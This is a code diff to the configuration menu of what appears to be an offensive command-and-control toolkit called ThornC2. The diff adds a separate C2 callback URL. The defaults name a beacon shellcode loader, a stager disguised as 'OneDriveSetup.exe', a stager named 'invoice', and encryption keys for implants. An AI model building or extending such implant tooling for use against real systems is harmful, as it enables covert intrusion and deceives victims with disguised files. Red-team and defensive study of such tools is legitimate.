@@ -23,6 +23,8 @@ DEFAULT_CONFIG = {
     "url":             "http://127.0.0.1",
     "loader_url":      "http://127.0.0.1/backdoors/implant/beacon.bin",
     "stager_url":      "http://127.0.0.1/backdoors/stagers/OneDriveSetup.exe",
+    # C2 server — what the station calls back to (ThornC2). Separate from station URL.
+    "c2_url":          "http://127.0.0.1",
     # Stager
     "stager_name":     "invoice",
     "stager_output":   "backdoors/stagers",
@@ -90,13 +92,14 @@ def show_config(cfg: dict):
     section("Current Configuration")
     station = _station_base(cfg)
     fields = [
-        ("Station",      station,           "base URL for all payloads"),
-        ("Key",          cfg["key"],        f"{len(cfg['key'])} / 32 bytes"),
-        ("IV",           cfg["iv"],         f"{len(cfg['iv'])} / 16 bytes"),
-        ("Implant ID",   cfg["imp_id"],     ""),
-        ("Implant URL",  cfg["url"],        "C2 beacon (= station)"),
-        ("Loader URL",   cfg["loader_url"], "shellcode the loader fetches"),
-        ("Stager URL",   cfg["stager_url"], "loader hosted on station"),
+        ("Station",      station,                        "base URL for all payloads"),
+        ("Key",          cfg["key"],                     f"{len(cfg['key'])} / 32 bytes"),
+        ("IV",           cfg["iv"],                      f"{len(cfg['iv'])} / 16 bytes"),
+        ("Implant ID",   cfg["imp_id"],                  ""),
+        ("Implant URL",  cfg["url"],                     "implant beacons here (station)"),
+        ("C2 URL",       cfg.get("c2_url", cfg["url"]), "station calls back here (ThornC2)"),
+        ("Loader URL",   cfg["loader_url"],              "shellcode the loader fetches"),
+        ("Stager URL",   cfg["stager_url"],              "loader hosted on station"),
     ]
     for name, val, note in fields:
         note_str = f"  {grey(note)}" if note else ""
@@ -122,9 +125,10 @@ def edit_config(cfg: dict) -> dict:
     cfg["imp_id"] = prompt("Implant ID              ", cfg["imp_id"], validate_imp_id)
 
     print(grey("\n  Override individual URLs (or press Enter to keep):"))
-    cfg["url"]        = prompt("Implant C2 URL          ", cfg["url"],        validate_url)
-    cfg["loader_url"] = prompt("Loader shellcode URL    ", cfg["loader_url"], validate_url)
-    cfg["stager_url"] = prompt("Stager download URL     ", cfg["stager_url"], validate_url)
+    cfg["url"]        = prompt("Implant URL  (→ station) ", cfg["url"],                     validate_url)
+    cfg["c2_url"]     = prompt("C2 URL       (→ ThornC2) ", cfg.get("c2_url", cfg["url"]), validate_url)
+    cfg["loader_url"] = prompt("Loader shellcode URL    ", cfg["loader_url"],               validate_url)
+    cfg["stager_url"] = prompt("Stager download URL     ", cfg["stager_url"],               validate_url)
 
     save_config(cfg)
     ok("Configuration saved to build_config.json")
